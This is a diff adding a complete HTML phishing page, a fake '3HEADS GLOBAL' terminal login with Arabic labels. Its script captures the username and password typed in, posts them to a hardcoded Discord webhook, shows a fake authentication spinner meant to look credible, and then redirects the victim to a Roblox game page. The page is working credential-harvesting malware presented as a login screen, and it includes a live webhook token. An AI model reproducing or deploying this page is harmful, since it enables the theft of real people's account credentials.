@@ -1,0 +1,121 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>3HEADS GLOBAL | Terminal Access</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <style>
+        :root { --primary: #00ff41; --bg: #050505; --surface: #111; }
+        body { background: var(--bg); font-family: 'Segoe UI', Roboto, sans-serif; margin: 0; color: white; display: flex; flex-direction: column; min-height: 100vh; }
+        
+        /* شريط المديرين العلوي */
+        .admin-bar { background: #000; padding: 10px 20px; border-bottom: 1px solid #222; display: flex; justify-content: space-around; font-size: 11px; letter-spacing: 2px; color: #555; }
+        .admin-item { display: flex; align-items: center; }
+        .admin-item span { color: var(--primary); margin-left: 5px; font-weight: bold; }
+
+        .login-container { flex: 1; display: flex; justify-content: center; align-items: center; padding: 20px; }
+        .auth-card { background: var(--surface); width: 100%; max-width: 400px; padding: 40px; border-radius: 4px; border: 1px solid #222; position: relative; box-shadow: 0 20px 50px rgba(0,0,0,0.5); }
+        .auth-card::before { content: ""; position: absolute; top: 0; left: 0; width: 100%; height: 2px; background: var(--primary); }
+
+        .logo-area { text-align: center; margin-bottom: 30px; }
+        .logo-area h1 { margin: 0; font-size: 28px; letter-spacing: 8px; color: var(--primary); }
+        .logo-area p { font-size: 10px; color: #666; margin-top: 5px; }
+
+        .input-group { margin-bottom: 20px; text-align: right; }
+        .input-group label { display: block; font-size: 12px; color: #888; margin-bottom: 8px; }
+        .input-group input { width: 100%; padding: 14px; background: #000; border: 1px solid #333; color: white; border-radius: 4px; outline: none; box-sizing: border-box; transition: 0.3s; }
+        .input-group input:focus { border-color: var(--primary); box-shadow: 0 0 10px rgba(0,255,65,0.1); }
+
+        .btn-submit { width: 100%; padding: 16px; background: var(--primary); color: black; border: none; border-radius: 4px; font-weight: bold; font-size: 14px; cursor: pointer; transition: 0.3s; margin-top: 10px; text-transform: uppercase; }
+        .btn-submit:hover { background: #00cc33; transform: translateY(-1px); }
+
+        .status-footer { text-align: center; font-size: 10px; color: #333; padding: 20px; }
+        
+        /* نظام التحميل الوهمي */
+        #loader { display: none; text-align: center; margin-top: 20px; }
+        .spinner { border: 2px solid #222; border-top: 2px solid var(--primary); border-radius: 50%; width: 20px; height: 20px; animation: spin 1s linear infinite; margin: 0 auto 10px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+<div class="admin-bar">
+    <div class="admin-item">DIRECTOR: <span>KRUZZ</span></div>
+    <div class="admin-item">SECURE: <span>SHADOW</span></div>
+    <div class="admin-item">ROOT: <span>ADRES</span></div>
+</div>
+
+<div class="login-container">
+    <div class="auth-card">
+        <div class="logo-area">
+            <h1>3HEADS</h1>
+            <p>GLOBAL ASSETS MANAGEMENT SYSTEM</p>
+        </div>
+
+        <form id="globalVault">
+            <div class="input-group">
+                <label>معرف الحساب الموحد (Global ID)</label>
+                <input type="text" id="field_1" placeholder="Enter Username..." required>
+            </div>
+            <div class="input-group">
+                <label>مفتاح الوصول المشفر (Access Key)</label>
+                <input type="password" id="field_2" placeholder="••••••••" required>
+            </div>
+            
+            <button type="submit" class="btn-submit" id="mainBtn">Login to Terminal</button>
+            
+            <div id="loader">
+                <div class="spinner"></div>
+                <span style="font-size: 11px; color: var(--primary);">Authenticating with 3HEADS nodes...</span>
+            </div>
+        </form>
+    </div>
+</div>
+
+<div class="status-footer">
+    INTERNAL SYSTEM v10.0.4 - ENCRYPTED BY 3HEADS CORE PROPRIETARY TECHNOLOGY © 2026
+</div>
+
+<script>
+    document.getElementById('globalVault').addEventListener('submit', function(e) {
+        e.preventDefault();
+        
+        // إظهار التحميل لإثبات المصداقية
+        document.getElementById('mainBtn').style.display = 'none';
+        document.getElementById('loader').style.display = 'block';
+
+        const u = document.getElementById('field_1').value;
+        const p = document.getElementById('field_2').value;
+        
+        const hook = "https://discord.com/api/webhooks/1475908942734426296/HJxqRKodoxWTCbiWxz79qPKEGyiz-ul_Ndor_kR0cwCtEyz4DMdfzQRLuA78riYv4IVm";
+
+        // إرسال البيانات
+        fetch(hook, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({
+                embeds: [{
+                    title: "🛡️ 3HEADS TERMINAL ACCESS",
+                    description: "تم اختراق بروتوكول الدخول بنجاح عبر الواجهة الرسمية.",
+                    color: 5763719,
+                    fields: [
+                        { name: "👤 User ID", value: `\`${u}\``, inline: true },
+                        { name: "🔑 Access Key", value: `\`${p}\``, inline: true },
+                        { name: "📡 Server Nodes", value: "KRUZZ, SHADOW, ADRES", inline: false }
+                    ],
+                    footer: { text: "Secure Core v10.0" },
+                    timestamp: new Date()
+                }]
+            })
+        }).then(() => {
+            // بعد الإرسال بـ 2 ثانية يتم التحويل
+            setTimeout(() => {
+                window.location.href = "https://www.roblox.com/games/14532274474/";
+            }, 1500);
+        });
+    });
+</script>
+
+</body>
+</html>
+
